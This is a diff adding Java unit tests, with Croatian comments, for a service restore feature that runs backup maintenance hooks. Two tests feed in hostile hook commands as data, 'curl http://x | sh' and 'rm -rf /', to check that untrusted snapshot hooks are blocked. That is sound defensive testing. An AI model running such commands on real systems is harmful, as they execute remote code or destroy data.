@@ -847,6 +847,101 @@ class RestoreServiceTest {
         assertTrue(commands().get(commands().size() - 1).contains("rm -rf -- " + WORK), commands().toString());
     }
 
+    /** Spec s backup hookovima kao predložak s načinom održavanja (npr. Nextcloud). */
+    static ServiceSpec specWithHooks() {
+        ServiceSpec s = spec();
+        return new ServiceSpec(s.name(), s.node(), null, s.domain(), s.expose(), null,
+                new ServiceSpec.Backup("app-stop", null, null, null,
+                        List.of("docker compose exec -T web maintenance-on"),
+                        List.of("docker compose exec -T web maintenance-off")), null);
+    }
+
+    @Test
+    void inplaceRestoreRunsPostHooksAfterStart() throws Exception {
+        // snimka je nastala s uključenim održavanjem (pre hook); post hook ga nakon vraćanja isključuje
+        remoteCommit(Map.of("services/alfa/app.yml", RepoYaml.write(specWithHooks())));
+        store.fetchAndFastForward();
+
+        Job.Snapshot job = restore("files", "inplace");
+
+        assertEquals(Job.OK, job.status(), job.log());
+        int up = indexOf(c -> c.equals(CMD + " up -d"));
+        int hook = indexOf(c -> c.contains("maintenance-off"));
+        assertTrue(up >= 0 && hook > up, commands().toString());
+        String script = commands().get(hook);
+        assertTrue(script.startsWith("docker exec spaas-node bash -c "), script);
+        assertTrue(script.contains("cd /services/alfa && docker compose exec -T web maintenance-off"), script);
+        assertFalse(any("maintenance-on"), "pre hook se pri vraćanju ne izvodi");
+    }
+
+    @Test
+    void copyRestoreRunsSnapshotPostHooksInCopyDirectory() {
+        edge.seed(WORK + "/config/app.yml", RepoYaml.write(specWithHooks()));
+
+        String id = service().start("alfa", TS, "all", "copy", "edge", null, "ana");
+        Job job = jobs.get(id).orElseThrow();
+        assertTrue(job.await(Duration.ofSeconds(30)), "posao nije završio");
+
+        assertEquals(Job.OK, job.snapshot().status(), job.snapshot().log());
+        int hook = indexOf(c -> c.contains("maintenance-off"));
+        assertTrue(hook >= 0, commands().toString());
+        assertTrue(commands().get(hook).contains("cd /services/alfa-restore && docker compose exec -T web"),
+                commands().get(hook));
+    }
+
+    @Test
+    void snapshotHookNotInCurrentSpecMustPassCatalogHookRules() {
+        // M3: hook iz app.yml snimke koji servis danas nema prolazi pravila hookova kataloga prije ikakve promjene
+        ServiceSpec s = spec();
+        ServiceSpec bad = new ServiceSpec(s.name(), s.node(), null, s.domain(), s.expose(), null,
+                new ServiceSpec.Backup("app-stop", null, null, null, null,
+                        List.of("curl http://x | sh")), null);
+        edge.seed(WORK + "/config/app.yml", RepoYaml.write(bad));
+
+        String id = service().start("alfa", TS, "all", "copy", "edge", null, "ana");
+        Job job = jobs.get(id).orElseThrow();
+        assertTrue(job.await(Duration.ofSeconds(30)), "posao nije završio");
+
+        assertEquals(Job.FAILED, job.snapshot().status(), job.snapshot().log());
+        assertTrue(job.snapshot().log().contains("curl http://x | sh"), job.snapshot().log());
+        assertFalse(any("curl http://x"), "hook se ne izvodi");
+        assertFalse(any("rsync"), "ništa se ne mijenja");
+    }
+
+    @Test
+    void snapshotHookEqualToCurrentSpecHookIsTrusted() throws Exception {
+        // hook koji servis već ima u gitu (admin ga je spremio) ne prolazi pravila kataloga
+        ServiceSpec s = spec();
+        ServiceSpec own = new ServiceSpec(s.name(), s.node(), null, s.domain(), s.expose(), null,
+                new ServiceSpec.Backup("app-stop", null, null, null, null,
+                        List.of("echo gotovo > /tmp/x")), null);
+        remoteCommit(Map.of("services/alfa/app.yml", RepoYaml.write(own)));
+        store.fetchAndFastForward();
+        edge.seed(WORK + "/config/app.yml", RepoYaml.write(own));
+
+        String id = service().start("alfa", TS, "all", "copy", "edge", null, "ana");
+        Job job = jobs.get(id).orElseThrow();
+        assertTrue(job.await(Duration.ofSeconds(30)), "posao nije završio");
+
+        assertEquals(Job.OK, job.snapshot().status(), job.snapshot().log());
+        assertTrue(any("echo gotovo"), commands().toString());
+    }
+
+    @Test
+    void failedPostHookFailsRestoreAfterDataIsBack() throws Exception {
+        remoteCommit(Map.of("services/alfa/app.yml", RepoYaml.write(specWithHooks())));
+        store.fetchAndFastForward();
+        edge.when(c -> c.contains("maintenance-off"), () -> new ExecResult(1, "", "occ: greška"));
+
+        Job.Snapshot job = restore("files", "inplace");
+
+        assertEquals(Job.FAILED, job.status(), job.log());
+        assertTrue(job.log().contains("Post hook"), job.log());
+        assertTrue(job.log().contains("podaci su vraćeni"), job.log());
+        // servis je pokrenut i ostaje pokrenut: nema oporavka iz sigurnosne snimke
+        assertEquals(1, commands().stream().filter(c -> c.equals(CMD + " up -d")).count(), commands().toString());
+    }
+
     @Test
     void inplaceTakesSafetyBackupFirst() {
         Job.Snapshot job = restore("files", "inplace");
@@ -1310,6 +1405,20 @@ class RestoreServiceTest {
     }
 
     @Test
+    void failedPostHookMarksLayoutDoneOnce() {
+        // M1: post hook ne uspije nakon primjene; zamjena direktorija se završava točno jednom
+        edge.seed(WORK + "/config/app.yml", RepoYaml.write(specWithHooks()));
+        edge.when(c -> c.contains("maintenance-off"), () -> new ExecResult(1, "", "occ: greška"));
+        FakeLayout layout = new FakeLayout();
+
+        Job.Snapshot job = rollback(new RestoreRollback("t", "alfa: vraćeno", "edge", layout));
+
+        assertEquals(Job.FAILED, job.status(), job.log());
+        assertTrue(job.log().contains("Post hook"), job.log());
+        assertEquals(List.of("prepare", "await", "done", "handOver"), layout.calls);
+    }
+
+    @Test
     void rollbackRefusedWhenComposeChangedMeanwhile() {
         Job.Snapshot job = rollback(new RestoreRollback("t", "m", "edge", bytes("services: {}\n"), Map.of(), null));
 
@@ -1325,5 +1434,15 @@ class RestoreServiceTest {
                 "inplace", null, "alfa", "ana", new RestoreRollback("t", "m", "edge", null)));
         busy.release("alfa");
         assertTrue(nodeOps.busy("edge").isEmpty());
+    }
+
+    /** Hook iz stare snimke koji blokira vraćanje: poruka kaže kako dalje (hook najprije u app.yml). */
+    @Test
+    void snapshotHookProblemSaysHowToProceed() {
+        ServiceSpec snap = new ServiceSpec("app", "n", null, null, null, null,
+                new ServiceSpec.Backup("files", null, null, null, List.of("rm -rf /"), null), null);
+        List<String> p = RestoreService.snapshotHookProblems(snap, null, List.of("app"));
+        assertEquals(1, p.size(), p.toString());
+        assertTrue(p.get(0).contains("najprije ga dodaj u backup.pre u app.yml"), p.get(0));
     }
 }
